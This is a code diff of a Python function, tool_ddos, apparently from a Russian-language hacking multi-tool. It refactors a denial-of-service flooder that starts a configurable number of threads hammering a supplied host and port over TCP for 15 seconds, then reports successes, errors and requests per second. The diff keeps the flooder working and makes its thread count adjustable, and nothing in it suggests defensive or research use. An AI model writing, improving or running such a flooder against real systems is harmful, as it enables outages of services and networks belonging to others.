@@ -1,26 +1,24 @@
 # -*- coding: utf-8 -*-
-"""Standalone function module: tool_ddos"""
-import os, sys, time, math, random, string, json, base64, hashlib, colorsys, codecs
-import urllib.parse, urllib.request, urllib.error, webbrowser
-import socket, threading, subprocess, ssl, shutil, re, platform, ipaddress
-from datetime import datetime, timezone
-from collections import Counter
-from queue import Queue
-from concurrent.futures import ThreadPoolExecutor, as_completed
-import pygame
+import time
+import urllib.parse
+import socket
+import threading
 import runtime as rt
-from locales import LANGUAGES, UI_TEXT, TOOLS_I18N
+
 
 def tool_ddos(target_and_port, results):
-    (target, port_text) = target_and_port
-    mode = 'tcp'
+    if len(target_and_port) >= 3:
+        target, port_text, threads_text = target_and_port[0], target_and_port[1], target_and_port[2]
+    else:
+        target, port_text, threads_text = target_and_port[0], target_and_port[1], ""
     host = target.strip()
+    if not host:
+        results.append('# ошибка: не указан целевой хост (автозапуск запрещён)')
+        return
     if '://' in host:
         host = urllib.parse.urlparse(host).hostname or host
     if ':' in host and (not port_text.strip()):
-        (h_part, p_part) = host.rsplit(':', 1)
-        host = h_part
-        port_text = p_part
+        host, port_text = host.rsplit(':', 1)
     try:
         port = int(port_text.strip())
         if not 1 <= port <= 65535:
@@ -28,11 +26,15 @@ def tool_ddos(target_and_port, results):
     except ValueError:
         port = 80
         results.append('# порт не указан или некорректен, используется 80')
-    results.append(f'[+] DoS генератор: {host}')
-    results.append(f'# режим: {mode}  хост: {host}  порт: {port}')
-    threads = 200
+    try:
+        active_threads = rt.set_threads(threads_text if str(threads_text).strip() else rt.threads)
+    except ValueError as e:
+        results.append(f'# ошибка настройки потоков: {e}')
+        return
     duration = 15
-    results.append(f'# потоков: {threads}  длительность: {duration}с')
+    results.append(f'[+] DoS генератор: {host}')
+    results.append(f'# режим: tcp  хост: {host}  порт: {port}')
+    results.append(f'# потоков (rt.threads): {active_threads}  длительность: {duration}с')
     stats = {'ok': 0, 'err': 0, 'running': True}
     lock = threading.Lock()
 
@@ -50,27 +52,35 @@ def tool_ddos(target_and_port, results):
             except Exception:
                 with lock:
                     stats['err'] += 1
-    ts = []
-    for _ in range(threads):
-        t = threading.Thread(target=worker, daemon=True)
+
+    ts = [threading.Thread(target=worker, daemon=True) for _ in range(active_threads)]
+    for t in ts:
         t.start()
-        ts.append(t)
     start = time.time()
     while time.time() - start < duration:
         time.sleep(1)
         elapsed = time.time() - start
         rps = stats['ok'] / elapsed if elapsed else 0
         rt.state['tool_status'] = f"ok={stats['ok']} err={stats['err']} rps={rps:.0f} t={elapsed:.0f}/{duration}с"
-        rt.state['tool_results'] = [f'[+] DoS генератор: {host}', f'# режим: {mode}  хост: {host}  порт: {port}', f'# потоков: {threads}  длительность: {duration}с', f'# прошло: {elapsed:.0f}/{duration}с', f"# успешно: {stats['ok']}  ошибок: {stats['err']}", f'# rps: {rps:.0f}']
+        rt.state['tool_results'] = [
+            f'[+] DoS генератор: {host}',
+            f'# режим: tcp  хост: {host}  порт: {port}',
+            f'# потоков (rt.threads): {active_threads}  длительность: {duration}с',
+            f'# прошло: {elapsed:.0f}/{duration}с',
+            f"# успешно: {stats['ok']}  ошибок: {stats['err']}",
+            f'# rps: {rps:.0f}',
+        ]
     stats['running'] = False
     for t in ts:
         t.join(timeout=2)
     dur = time.time() - start
     results.clear()
-    results.append(f'[+] DoS генератор: {host}')
-    results.append(f'# режим: {mode}  хост: {host}  порт: {port}')
-    results.append(f'# потоков: {threads}  длительность: {duration}с')
-    results.append(f'# фактическая длительность: {dur:.1f}с')
-    results.append(f"# успешных запросов: {stats['ok']}")
-    results.append(f"# ошибок: {stats['err']}")
-    results.append(f"# средний rps: {(stats['ok'] / dur if dur else 0):.1f}")
+    results.extend([
+        f'[+] DoS генератор: {host}',
+        f'# режим: tcp  хост: {host}  порт: {port}',
+        f'# потоков (rt.threads): {active_threads}  длительность: {duration}с',
+        f'# фактическая длительность: {dur:.1f}с',
+        f"# успешных запросов: {stats['ok']}",
+        f"# ошибок: {stats['err']}",
+        f"# средний rps: {(stats['ok'] / dur if dur else 0):.1f}",
+    ])
